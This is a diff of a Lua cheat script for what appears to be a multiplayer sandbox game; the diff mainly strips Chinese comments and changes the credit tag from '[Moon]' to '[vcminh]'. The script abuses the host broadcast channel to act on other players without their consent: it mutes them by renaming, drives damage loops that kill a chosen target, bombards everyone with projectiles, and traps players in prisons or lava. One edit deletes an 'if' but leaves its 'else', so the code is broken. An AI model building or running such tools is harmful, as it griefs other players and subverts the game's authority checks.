+    "Bên trái hủy\nBên phải chọn mục tiêu để cấm chat",  
+    "Đóng",    
+    nil,    
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：取消
+        if btnType == 0 then  
             ShowGameTipsWithoutFilter("#cFF0000Đã hủy")
             
-        elseif btnType == 1 then  -- 右边按钮：选择目标
-            -- 检查是否在游戏中
+        elseif btnType == 1 then  
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 return
             end
-            
-            -- 预加载玩家列表
+
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
+
             local uin_list = GetPlayerUinList()
             
             if #uin_list == 0 then
                 ShowGameTipsWithoutFilter("#cFF0000Phòng hiện tại không có người chơi khác")
                 return
             end
-            
-            -- 构建玩家列表数据
+
             local data = {
                 visit = {
                     history_num = "Chọn người chơi cần cấm chat",
@@ -3640,38 +3435,30 @@ GetInst("MessageBoxInterface"):dualBtnBox(
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
+
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần cấm chat")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để cấm chat")
-            
-            -- 设置点击事件
+
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
+
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
             
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
+
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
+
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
+
                 local targetUin = this:GetClientID()
-                
-                ---=== 白名单检查开始 ===---
+
                     if whitelist[targetUin] then
                         ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
                         return
                     end
-                    ---=== 白名单检查结束 ===---
-                
-                -- ===== 修改名字代码（只执行一次）=====
+
                 local tdata = {}
                 tdata[1] = "actor"
                 tdata[2] = "setnickname"
@@ -3681,7 +3468,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                     ShowGameTipsWithoutFilter("#c00ffffĐã thay đổi người chơi " .. targetUin .. " trạng thái cấm chat")
                 end)
-                -- ===================================
+
             end
         end
     end
@@ -3691,33 +3478,27 @@ end
 
 function wjzc()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 玩家自残功能（左边停止，右边开启并选择目标）
+
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng tự gây sát thương\nBên phải bật và chọn mục tiêu",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng tự gây sát thương\nBên phải bật và chọn mục tiêu", 
+    "Đóng",    
+    nil,     
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止自残 =====
+        if btnType == 0 then 
             _G.zc_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng tự gây sát thương")
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启自残 =====
+
+        elseif btnType == 1 then 
             _G.zc_enabled = true
-            
-            -- 检查是否在游戏中
+
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.zc_enabled = false
                 return
             end
-            
-            -- 预加载玩家列表
+
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
+
             local uin_list = GetPlayerUinList()
             
             if #uin_list == 0 then
@@ -3725,8 +3506,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 _G.zc_enabled = false
                 return
             end
-            
-            -- 构建玩家列表数据
+
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu tự gây sát thương",
@@ -3739,69 +3519,55 @@ GetInst("MessageBoxInterface"):dualBtnBox(
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
+
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần tự gây sát thương")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để bắt đầu tự gây sát thương")
-            
-            -- 设置点击事件
+
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
+
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
             
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
+
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
+
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
+
                 local targetUin = this:GetClientID()
-                ---=== 白名单检查开始 ===---
+
                     if whitelist[targetUin] then
                         ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
-                        _G.zc_enabled = false  -- 停止本次秒杀
+                        _G.zc_enabled = false 
                         return
                     end
-                    ---=== 白名单检查结束 ===---
-                
+
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn người chơi:" .. targetUin .. ", bắt đầu vòng lặp tự gây sát thương")
-                
-                -- 启动自残循环
+
                 threadpool:work(function()
                     local loopCount = 0
                     local myUin = AccountManager:getUin()
                     
                     while _G.zc_enabled do
                         loopCount = loopCount + 1
-                        
-                        -- ===== 自残代码 =====
-                        -- 参数说明：{攻击者UIN, 受害者UIN, 伤害值, 未知参数}
-                        -- 这里让玩家攻击自己（自残）
+
                         local tdata = {
                             [1] = "actor",
                             [2] = "playerHurt",
-                            [3] = {targetUin, targetUin, 5000, 0}  -- 自己打自己
+                            [3] = {targetUin, targetUin, 5000, 0}  
                         }
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                         end)
-                        -- ===================
-                        
-              
-                        
-                        threadpool:wait(0.1)  -- 0.2秒自残一次
+                        threadpool:wait(0.1) 
                     end
                     
                     ShowGameTipsWithoutFilter("#cFF0000Vòng lặp tự gây sát thương đã kết thúc,")
                 end)
             end
-            -- ====================
+
         end
     end
 )
@@ -3809,27 +3575,22 @@ end
 
 function ztmn()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 炸图模拟器功能（左边停止，右边开启）
+
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng phá bản đồ\nBên phải bật phá bản đồ",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng phá bản đồ\nBên phải bật phá bản đồ", 
+    "Đóng",  
+    nil,      
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止炸图 =====
+        if btnType == 0 then  
             _G.ztmn_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng phá bản đồ")
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启炸图 =====
+        elseif btnType == 1 then 
             _G.ztmn_enabled = true
             ShowGameTipsWithoutFilter("#c00ffffĐã bật phá bản đồ")
-            
-            -- 启动炸图循环
+
             threadpool:work(function()
                 while _G.ztmn_enabled do
-                    -- 获取当前房间所有玩家
+
                     local size = ClientCurGame:requireArrayOfPlayers(-1, -1)
                     local myUin = AccountManager:getUin()
                     
@@ -3840,15 +3601,13 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         if targetPlayer then
                             local targetUin = targetPlayer:getUin()
                             if targetUin ~= myUin then
-                                -- 获取目标位置
+
                                 local x, z, y = targetPlayer:getPosition(0, 0, 0)
                                 local scaled_x, scaled_y, scaled_z = x * 0.01, y * 0.01, z * 0.01
-                                
-                                -- 获取自己位置
+
                                 local my_x, my_y, my_z = CurMainPlayer:getPosition(0, 0, 0)
                                 local new_x, new_y, new_z = my_x / 100, my_y / 100, my_z / 100
-                                
-                                -- 发射投掷物（火龙果）
+
                                 local tdata = {
                                     [1] = "world",
                                     [2] = "spawnProjectile",
@@ -3861,28 +3620,25 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         end
                     end
                     
-                    threadpool:wait(0.1)  -- 0.1秒发射一轮
+                    threadpool:wait(0.1)
                 end
             end)
-            -- ====================
         end
     end
 )
 end
 function gbtk()
--- 改变天空功能（左边停止，右边开启）
+
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng nhấp nháy bầu trời\nBên phải bật nhấp nháy bầu trời",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng nhấp nháy bầu trời\nBên phải bật nhấp nháy bầu trời",  
+    "Đóng",     
+    nil,   
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止天空闪烁 =====
+        if btnType == 0 then 
             _G.skybox_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng nhấp nháy bầu trời")
-            
-            -- 恢复默认天空盒
+
             threadpool:work(function()
                 threadpool:wait(0.5)
                 if not _G.skybox_enabled then
@@ -3897,20 +3653,16 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     ShowGameTipsWithoutFilter("#c00ffffĐã khôi phục skybox mặc định")
                 end
             end)
-            -- =========================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启天空闪烁 =====
+
+        elseif btnType == 1 then 
             _G.skybox_enabled = true
             ShowGameTipsWithoutFilter("#c00ffffĐã bật nhấp nháy bầu trời")
-            
-            -- 启动天空闪烁循环
+
             threadpool:work(function()
                 local skyboxIds = {30005, 30006, 30007, 30008, 30009}
                 local index = 1
-                
+
                 while _G.skybox_enabled do
-                    -- 设置天空盒
                     local tdata = {
                         [1] = "world",
                         [2] = "SetSkyBoxMaps",
@@ -3919,15 +3671,14 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     pcall(function() 
                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                     end)
-                    
-                    -- 切换到下一个
+
                     index = index + 1
                     if index > #skyboxIds then index = 1 end
                     
-                    threadpool:wait(0.2)  -- 0.3秒切换一次
+                    threadpool:wait(0.2)  
                 end
             end)
-            -- =========================
+
         end
     end
 )
@@ -3935,7 +3686,7 @@ end
 
 
 function sjls()
-    -- 先检查是否在游戏中
+
     if not ClientCurGame or not ClientCurGame:isInGame() then
         ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
         return
@@ -4050,7 +3801,7 @@ function qseb()
             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
             ShowGameTipsWithoutFilter("#c00ff00[Biến hóa] " .. selectedId)
         end
-        ShowGameTipsWithoutFilter("#c00ff00[Moon] Đã mở nút 72 phép biến hóa!")
+        ShowGameTipsWithoutFilter("#c00ff00[vcminh] Đã mở nút 72 phép biến hóa!")
     end
 end
 
@@ -4072,7 +3823,7 @@ function sjyd()
                 end
             end)
         end
-        ShowGameTipsWithoutFilter("#c00ff00[Moon] Đã mở nút dịch chuyển tức thời!")
+        ShowGameTipsWithoutFilter("#c00ff00[vcminh] Đã mở nút dịch chuyển tức thời!")
     end
 end
 
@@ -4158,29 +3909,26 @@ end
 function czjy()
     local x, y, z = CurMainPlayer:getPosition(0, 0, 0)
     local base_x, base_y, base_z = x / 100, y / 100, z / 100
+
+    local width = 15   
+    local height = 8   
+    local depth = 15  
     
-    -- 中型监狱尺寸
-    local width = 15      -- X轴方向宽度
-    local height = 8      -- Y轴方向高度
-    local depth = 15      -- Z轴方向深度
-    
-    local start_x = base_x + 5   -- 从玩家位置稍微偏移
-    local start_y = base_y       -- 从玩家脚下开始
-    local start_z = base_z - 8   -- 向后偏移
+    local start_x = base_x + 5   
+    local start_y = base_y     
+    local start_z = base_z - 8 
     
     print("开始创建中型露天监狱（15x8x15）")
-    
-    -- 创建四周墙壁和地板
+
     for dx = 0, width - 1 do
         for dy = 0, height - 1 do
             for dz = 0, depth - 1 do
+
+                local isWall = (dx == 0 or dx == width - 1 or   
+                               dz == 0 or dz == depth - 1 or  
+                               dy == 0)         
                 
-                -- 墙壁或地板（不包括顶部）
-                local isWall = (dx == 0 or dx == width - 1 or    -- 前后墙
-                               dz == 0 or dz == depth - 1 or    -- 左右墙
-                               dy == 0)                          -- 地板
-                
-                if isWall and dy < height - 1 then  -- 排除顶部
+                if isWall and dy < height - 1 then  
                     local current_x = start_x + dx
                     local current_y = start_y + dy
                     local current_z = start_z + dz
@@ -4195,8 +3943,7 @@ function czjy()
             end
         end
     end
-    
-    -- 放置顶部空气方块
+
     local top_y = start_y + height - 1
     for dx = 0, width - 1 do
         for dz = 0, depth - 1 do
@@ -4211,8 +3958,7 @@ function czjy()
             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, air_data)
         end
     end
-    
-    -- 创建入口（正面中间）
+
     local doorX = start_x + math.floor(width / 2)
     local doorY = start_y + 1
     local doorZ = start_z
@@ -4223,41 +3969,33 @@ function czjy()
 end
                    
 
-
-
--- ==================== 基础功能 ====================
 function czhh()
--- 生成五层巨型花环（每层明显分开）
 
     local x, y, z = CurMainPlayer:getPosition(0, 0, 0)
     local center_x, center_y, center_z = x / 100, y / 100, z / 100
-    
-    -- 五层鲜花ID
+
     local flowerIds = {200398, 200405, 200417, 200398, 200405,200398,200405,200417,200398,200417,200405}
-    
-    -- 五层半径：15, 30, 45, 60, 75米（稍微拉大间距）
+
     local radius = {5.0,10.0,15.0,20.0,25.0, 30.0,35.0,40.0, 45.0, 60.0, 75.0}
-    
-    -- 五层花朵数量（按周长比例增加）
+
     local flowerCount = {
-    math.floor(2 * math.pi * 5 * 0.8),   -- 约75朵
-    math.floor(2 * math.pi * 10 * 0.8),   -- 约75朵
+    math.floor(2 * math.pi * 5 * 0.8),  
+    math.floor(2 * math.pi * 10 * 0.8),  
         math.floor(2 * math.pi * 15 * 0.8), 
-        math.floor(2 * math.pi * 20 * 0.8),   -- 约75朵  
-        math.floor(2 * math.pi * 25 * 0.8),   -- 约75朵
+        math.floor(2 * math.pi * 20 * 0.8),  
+        math.floor(2 * math.pi * 25 * 0.8),  
         
-        math.floor(2 * math.pi * 30 * 0.8),   -- 约150朵
-        math.floor(2 * math.pi * 35 * 0.8),   -- 约75朵
-        math.floor(2 * math.pi * 40 * 0.8),   -- 约75朵
-        math.floor(2 * math.pi * 45 * 0.8),   -- 约226朵
-        math.floor(2 * math.pi * 60 * 0.8),   -- 约301朵
-        math.floor(2 * math.pi * 75 * 0.8)    -- 约377朵
+        math.floor(2 * math.pi * 30 * 0.8),  
+        math.floor(2 * math.pi * 35 * 0.8),  
+        math.floor(2 * math.pi * 40 * 0.8),  
+        math.floor(2 * math.pi * 45 * 0.8), 
+        math.floor(2 * math.pi * 60 * 0.8),  
+        math.floor(2 * math.pi * 75 * 0.8)   
     }
     
     ShowGameTipsWithoutFilter("#c00ff00Bắt đầu tạo vòng hoa khổng lồ 11 tầng")
     ShowGameTipsWithoutFilter("#c00ff00Tổng số hoa khoảng" .. (flowerCount[1]+flowerCount[2]+flowerCount[3]+flowerCount[4]+flowerCount[5]+flowerCount[6]+flowerCount[7]+flowerCount[8]+flowerCount[9]+flowerCount[10]+flowerCount[11]) .. " bông")
-    
-    -- 地面基础高度
+
     local ground_y = center_y + 0.2
     
     for layer = 1, 11 do
@@ -4268,23 +4006,20 @@ function czhh()
         ShowGameTipsWithoutFilter("#cFFAA00Đang tạo tầng " .. layer .. ", bán kính" .. currentRadius .. " mét, khoảng cách" .. (radius[layer] - (radius[layer-1] or 0)) .. " mét")
         
         for i = 1, currentCount do
-            -- 均匀分布角度
+
             local angle = (i - 1) * (2 * math.pi / currentCount)
-            
-            -- 稍微加一点随机偏移，让花环更自然（但不影响层间距）
+
             local rand_angle = (math.random() - 0.5) * 0.1
             local rand_radius = (math.random() - 0.5) * 0.3
             local final_angle = angle + rand_angle
             local final_radius = currentRadius + rand_radius
-            
-            -- 计算坐标
+
             local offset_x = math.cos(final_angle) * final_radius
             local offset_z = math.sin(final_angle) * final_radius
             
             local flower_x = center_x + offset_x
             local flower_z = center_z + offset_z
-            
-            -- 所有花都种在地上
+
             local tdata = {
                 [1] = "block",
                 [2] = "placeBlock",
@@ -4304,7 +4039,7 @@ end
 function zdhy()
     ShowPlayerList(function(uin)
      if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
+
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -4357,7 +4092,7 @@ end
 function qxwj()
     ShowPlayerList(function(uin)
      if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
+
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -4574,21 +4309,16 @@ end
 
 
 function dtly()
--- 获取玩家当前位置作为中心点
+
 local x, y, z = CurMainPlayer:getPosition(0, 0, 0)
 local center_x, center_y, center_z = x / 100, y / 100, z / 100
 
--- 球体半径
 local radius = 10
 
--- 外层岩浆半径（比球体大2格）
 local outer_radius = radius + 2
 
--- 最外层空气墙半径（比岩浆大3格）
 local airwall_radius = outer_radius + 3
 
-
--- 第一步：生成内层空心球体（1221）
 for ix = -radius, radius do
     for iy = -radius, radius do
         for iz = -radius, radius do
@@ -4605,7 +4335,6 @@ for ix = -radius, radius do
     end
 end
 
--- 第二步：生成中层岩浆包裹层（5）
 for ix = -outer_radius, outer_radius do
     for iy = -outer_radius, outer_radius do
         for iz = -outer_radius, outer_radius do
@@ -4622,7 +4351,6 @@ for ix = -outer_radius, outer_radius do
     end
 end
 
--- 第三步：生成最外层空气墙（1001）
 for ix = -airwall_radius, airwall_radius do
     for iy = -airwall_radius, airwall_radius do
         for iz = -airwall_radius, airwall_radius do
@@ -4639,32 +4367,30 @@ for ix = -airwall_radius, airwall_radius do
     end
 end
 
--- 第四步：在单挑领域附近循环播放闪电（增强版）
+
 ShowGameTipsWithoutFilter("#c00ff00Bắt đầu phát sét lặp quanh khu vực...")
 
 threadpool:work(function()
-    -- 生成36个闪电位置（球面分布）
+
     local lightning_positions = {}
-    
-    -- 生成多圈不同高度的闪电
-    for radius_mult = 1, 3 do  -- 3圈不同距离
+
+    for radius_mult = 1, 3 do  
         local current_radius = airwall_radius + 3 + radius_mult * 2
         
-        for angle1 = 0, 360, 30 do  -- 水平方向每30度一个
-            for angle2 = -60, 60, 30 do  -- 垂直方向每30度一个
+        for angle1 = 0, 360, 30 do  
+            for angle2 = -60, 60, 30 do  
                 local rad1 = math.rad(angle1)
                 local rad2 = math.rad(angle2)
                 
                 local px = center_x + current_radius * math.cos(rad1) * math.cos(rad2)
-                local py = center_y + current_radius * math.sin(rad2) + 5  -- 抬高5米
+                local py = center_y + current_radius * math.sin(rad2) + 5 
                 local pz = center_z + current_radius * math.sin(rad1) * math.cos(rad2)
                 
                 table.insert(lightning_positions, {x = px, y = py, z = pz})
             end
         end
     end
-    
-    -- 添加一些随机位置的闪电
+
     for i = 1, 20 do
         local random_angle = math.random(0, 360)
         local random_height = math.random(-10, 20)
@@ -4682,12 +4408,10 @@ threadpool:work(function()
     
     local index = 1
     while true do
-        -- 同时播放多个闪电（增加密度）
-        for i = 1, 5 do  -- 每次同时播放5个闪电
+        for i = 1, 5 do  
             local pos_index = (index + i * 7) % #lightning_positions + 1
             local pos = lightning_positions[pos_index]
-            
-            -- 随机大小和持续时间
+
             local scale = math.random(2, 5)
             local duration = math.random(15, 25)
             
@@ -4703,15 +4427,10 @@ threadpool:work(function()
             index = 1
         end
         
-        threadpool:wait(0.05)  -- 更快频率
+        threadpool:wait(0.05)  
     end
 end)
-
 end
-
-
-   
-   
 function cggj()
     if ClientCurGame:isInGame() then
         local tdata = {
@@ -4760,16 +4479,15 @@ end
 
 function wjgr()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 跟随功能（左停止，右开启选择目标跟随自己）
+
 GetInst("MessageBoxInterface"):dualBtnBox(
     "Bên trái dừng theo dõi\nBên phải bật và chọn mục tiêu",
     "Chức năng theo dõi",
     nil,
     function(userData, btnType)
-        if btnType == 0 then  -- 左侧：停止跟随
+        if btnType == 0 then  
             _G.follow_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã tắt theo dõi")
-            -- 恢复所有人移动权限
             threadpool:work(function()
                 threadpool:wait(0.5)
                 if not _G.follow_enabled then
@@ -4790,9 +4508,9 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 end
             end)
 
-        elseif btnType == 1 then  -- 右侧：开启跟随
+        elseif btnType == 1 then  
             _G.follow_enabled = true
-            -- 判断是否在游戏内
+
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.follow_enabled = false
@@ -4807,7 +4525,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 return
             end
 
-            -- 玩家列表UI配置
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu theo dõi",
@@ -4833,18 +4550,16 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
                 local targetUin = this:GetClientID()
 
-                -- 白名单拦截
-
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn người chơi"..targetUin..", liên tục đi theo bản thân")
-                -- 跟随循环线程
+
                 threadpool:work(function()
                     while _G.follow_enabled do
-                        -- 获取自身坐标
+
                         local x, y, z = CurMainPlayer:getPosition(0, 0, 0)
                         local new_x = x / 100
                         local new_y = y / 100
                         local new_z = z / 100
-                        -- 导航跟随指令
+
                         local tdata = {}
                         tdata[1] = "actor";
                         tdata[2] = "tryNavigationToPos";
@@ -4866,7 +4581,7 @@ end
 function qzhy()
     ShowPlayerList(function(uin)
      if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
+
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -4900,7 +4615,6 @@ end
 function qswj()
     ShowPlayerList(function(uin)
      if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -4919,31 +4633,29 @@ end
 
 
 function pbsw()
--- 获取死亡界面整套MVC
+
 local DeathFrameCtrl, DeathFrameModel, DeathFrameView = GetInst("MiniUIManager"):GetMVC("DeathFrameAutoGen")
 
--- 死亡弹窗拦截统一回调
 local function BlockDeathUI()
-    -- 关闭死亡界面容器
+
     GetInst("MiniUIManager"):CloseUI("DeathFrameAutoGen")
-    -- 可选弹出提示，不需要可以删掉
+
     ShowGameTipsWithoutFilter("#RĐã chặn cửa sổ tử vong")
 end
 
--- 重写死亡事件分发入口，拦截弹出逻辑
 local Old_FGUIHandleEvent = DeathFrameCtrl.FGUIHandleEvent
 function DeathFrameCtrl:FGUIHandleEvent(eventName)
-    -- 捕获主角死亡事件直接拦截
+
     if eventName == "GE_MAINPLAYER_DIE" then
-        -- 延迟极短时间，循环两次发送改血广播
+
         threadpool:delay(0.00000001, function()
-            -- 循环2次发送setAtt指令
+
             for i = 1, 2 do
                 local tdata = {}
                 tdata[1] = "player";
                 tdata[2] = "setAtt";
                 tdata[3] = {AccountManager:getUin(),5201314,2}
-                -- 向宿主广播任务消息
+
                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
             end
         end)
@@ -4951,11 +4663,10 @@ function DeathFrameCtrl:FGUIHandleEvent(eventName)
         BlockDeathUI()
         return
     end
-    -- 其余事件保留原有逻辑正常执行
+
     return Old_FGUIHandleEvent(self, eventName)
 end
 
--- 额外兜底：重写界面刷新前置方法，就算界面要创建也直接拦截
 local Old_BeforeRefresh = DeathFrameCtrl.BeforeRefresh
 function DeathFrameCtrl:BeforeRefresh()
     BlockDeathUI()
@@ -5016,7 +4727,6 @@ function lua_load_OnClick()
     end)
 end
 
--- ==================== 主菜单 ====================
 function Functions(texta, gnaaa)
     local songbookv = GetInst("MiniUIManager"):GetMVC("main_songbookAutoGen")
     
@@ -5034,7 +4744,7 @@ function Functions(texta, gnaaa)
 local strs = {}
 for i = 1, #gnaaa do
     if i == 4 then
-        table.insert(strs, "Phát nhạc")   -- 第四区显示为“播放音乐”
+        table.insert(strs, "Phát nhạc")   
     else
         table.insert(strs, "Chức năng" .. i .. "Khu")
     end
@@ -5047,10 +4757,7 @@ for i = 1, #strs do
     itemObj:setName(i)
 end
 end
-    
-    
-    
-    
+
     function songbookv:RenderListItem2(scoreDef, itemObj, i)
         itemObj:getController("推荐乐器"):setSelectedIndex(7)
         itemObj:getChild("n16"):setText(scoreDef[1])
@@ -5093,14 +4800,11 @@ end
     GetInst("MiniUIManager"):OpenUI("main_songbook", "miniui/miniworld/music_roleplay", "main_songbookAutoGen")
 end
 
-    
     function SetMenuFrameFAQBtn()
     getglobal("SetMenuFrame"):Hide();
-    
-    -- 获取当前设备的ID
+
     local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
+
     if not author[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho tác giả", 3)
         return
@@ -5155,20 +4859,6 @@ ShowTextInputSafe(function(text)
         end
     end)
 end
-    
-    
-  ---------
-
-    
-      
-        
-          ----------自定义召唤生物  
-    
-    
-    
- --------------------
- 
-
 function SwithLangFrame_OnShow()
 	if ClientCurGame and ClientCurGame:isInGame() then
 		ClientCurGame:setOperateUI(true)
@@ -5354,163 +5044,110 @@ txt_:SetText(GetS(9991))
 	end
 end
 
-
--- ============================================================================
--- 函数名：setLangChecked
--- 功能：设置语言选择界面中当前选中语言的按钮状态（禁用/启用）
--- 参数：op - 当前选中的语言ID（数值类型）
--- 返回值：无
--- ============================================================================
 function setLangChecked(op)
-    -- 判断当前游戏环境是否为海外版（游戏环境ID >= 10 为海外版）
+
     local isOversea = get_game_env() >= 10
-    
-    -- ========== 海外版语言列表配置 ==========
-    if isOversea then
-        -- 海外版语言ID映射表（索引从0开始，与UI按钮索引对应）
-        -- 注意：这里的顺序决定了按钮的排列顺序
+
+
         lang_list = {
-            2,   -- 索引0：语言ID 2
-            1,   -- 索引1：语言ID 1
-            3,   -- 索引2：语言ID 3
-            4,   -- 索引3：语言ID 4
-            5,   -- 索引4：语言ID 5
-            6,   -- 索引5：语言ID 6
-            7,   -- 索引6：语言ID 7
-            8,   -- 索引7：语言ID 8
-            9,   -- 索引8：语言ID 9
-            10,  -- 索引9：语言ID 10
-            11,  -- 索引10：语言ID 11
-            12,  -- 索引11：语言ID 12
-            13,  -- 索引12：语言ID 13
-            14,  -- 索引13：语言ID 14
-            15,  -- 索引14：语言ID 15
-            16,   -- 索引15：语言ID 16
+            2,  
+            1,  
+            3,   
+            4, 
+            5,  
+            6, 
+            7,  
+            8,  
+            9,  
+            10, 
+            11, 
+            12, 
+            13,  
+            14,  
+            15,  
+            16,  
             17
         }
-        
-        -- 遍历海外版语言列表，设置每个按钮的状态
+
         for k, v in pairs(lang_list) do
-            -- 根据索引构建按钮名称（海外版按钮名称格式：SwitchLangFrameLayoutOverseaLang + 索引）
-            -- 注意：k从1开始，需要减1得到0基索引
+
             local btn = getglobal("SwitchLangFrameLayoutOverseaLang" .. k - 1)
             
             if btn then
-                -- 如果当前语言ID匹配，则禁用该按钮（表示当前选中）
+
                 if v == op then
-                    Log("v==" .. op)  -- 调试日志：匹配成功
-                    btn:Enable()       -- 启用按钮（可点击）
+                    Log("v==" .. op)  
+                    btn:Enable()   
                 else
-                    -- 如果不匹配，则启用并取消选中状态
-                    Log("v!=" .. op)  -- 调试日志：不匹配
-                    btn:Enable()       -- 启用按钮（可点击）
-                    btn:DisChecked()   -- 取消选中状态（取消高亮/勾选）
+                    Log("v!=" .. op)  
+                    btn:Enable()    
+                    btn:DisChecked() 
                 end
             end
         end
-        
-    -- ========== 国内版语言列表配置 ==========
     else
-        -- 遍历国内版语言列表（lang_list 应该在其他地方定义）
         for k, v in pairs(lang_list) do
-            -- 国内版按钮名称格式：SwitchLangFrameLayoutLang + 语言ID
             local btn = getglobal("SwitchLangFrameLayoutLang" .. v)
             
             if btn then
-                -- 如果当前语言ID匹配，则禁用该按钮
+
                 if v == op then
-                    Log("v==" .. op)  -- 调试日志：匹配成功
-          btn:Enable()       -- 启用按钮（可点击）
+                    Log("v==" .. op) 
+          btn:Enable()   
                 else
-                    -- 如果不匹配，则启用并取消选中状态
-                    Log("v!=" .. op)  -- 调试日志：不匹配
-                    btn:Enable()       -- 启用按钮（可点击）
-                    btn:DisChecked()   -- 取消选中状态（取消高亮/勾选）
+                    Log("v!=" .. op) 
+                    btn:Enable()     
+                    btn:DisChecked()   
                 end
             end
         end
     end
 end
 
-
-
--- ============================================================================
--- 函数名：SwithLangFrame_OnClick
--- 功能：处理语言切换界面中语言按钮的点击事件
